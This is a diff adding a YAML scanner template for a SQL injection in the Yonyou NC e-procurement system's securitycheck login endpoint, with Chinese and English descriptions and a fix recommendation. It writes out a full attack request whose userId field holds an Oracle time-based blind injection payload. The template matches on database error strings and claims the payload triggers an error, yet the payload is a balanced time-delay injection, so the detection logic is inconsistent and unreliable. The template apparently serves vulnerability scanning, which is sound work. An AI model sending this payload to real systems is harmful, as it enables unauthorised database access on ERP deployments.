@@ -1,0 +1,125 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0318
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ebs/securitycheck
+    Headers: |-
+      Method: POST securitycheck HTTP/1.1
+      Content-Type: application/x-www-form-urlencoded;charset=UTF-8
+      Cookie: JSESSIONID=691A17DA3C872E1E35BACBE499022DE4.server; JSESSIONID=D80A3F043CD6E898C2076206848019D9.server
+    PostData: '&accountCode=ERP%E7%B3%BB%E7%BB%9F&accountCodeValue=0001&datasource=design&corpCode=&maxWindow=0&compressStream=1&corpName=&workdate=123-09-22&userId=11'' AND 1129=DBMS_PIPE.RECEIVE_MESSAGE(CHR(106)||CHR(121)||CHR(69)||CHR(110),5) AND ''Fjnc''=''Fjnc&password=11&&pageUniqueId=328c7f3e-aea1-4bcf-bd91-05e0d2804719&pageId=login&isAjax=1'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友nc电子采购信息系统securitycheck存在sql注入
+    Description: |-
+      ```
+      POST /ebs/securitycheck HTTP/1.1
+      Host: ip
+      Content-Length: 237
+      Method: POST securitycheck HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/117.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded;charset=UTF-8
+      Accept: */*
+      Origin: http://ip
+      Referer: http://ip/ebs/core/login/login.jsp
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+      Cookie: JSESSIONID=691A17DA3C872E1E35BACBE499022DE4.server; JSESSIONID=D80A3F043CD6E898C2076206848019D9.server
+      Connection: close
+
+      &accountCode=ERP%E7%B3%BB%E7%BB%9F&accountCodeValue=0001&datasource=design&corpCode=&maxWindow=0&compressStream=1&corpName=&workdate=123-09-22&userId=11' AND 1129=DBMS_PIPE.RECEIVE_MESSAGE(CHR(106)||CHR(121)||CHR(69)||CHR(110),5) AND 'Fjnc'='Fjnc&password=11&&pageUniqueId=328c7f3e-aea1-4bcf-bd91-05e0d2804719&pageId=login&isAjax=1
+      ```
+
+      ![image-20240525131651949](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405251316035.png)
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹：body="UClient.dmg"
+  en:
+    Name: Yonyou nc E-Procurement Information System securitycheck SQL Injection
+    Description: |-
+      ```
+      POST /ebs/securitycheck HTTP/1.1
+      Host: ip
+      Content-Length: 237
+      Method: POST securitycheck HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/117.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded;charset=UTF-8
+      Accept: */*
+      Origin: http://ip
+      Referer: http://ip/ebs/core/login/login.jsp
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+      Cookie: JSESSIONID=691A17DA3C872E1E35BACBE499022DE4.server; JSESSIONID=D80A3F043CD6E898C2076206848019D9.server
+      Connection: close
+
+      &accountCode=ERP%E7%B3%BB%E7%BB%9F&accountCodeValue=0001&datasource=design&corpCode=&maxWindow=0&compressStream=1&corpName=&workdate=123-09-22&userId=11' AND 1129=DBMS_PIPE.RECEIVE_MESSAGE(CHR(106)||CHR(121)||CHR(69)||CHR(110),5) AND 'Fjnc'='Fjnc&password=11&&pageUniqueId=328c7f3e-aea1-4bcf-bd91-05e0d2804719&pageId=login&isAjax=1
+      ```
+
+      ![image-20240525131651949](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405251316035.png)
+      The injected payload causes a database error; it is judged when the response body exhibits database error signatures — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      No match when the application shows a uniform error page or disables detailed errors (use a boolean-based or time-based blind template instead); the error signature list can be added to or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable detailed database error output and return a uniform error page in production.
+    AffectedProducts: 'Fingerprint: body="UClient.dmg"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
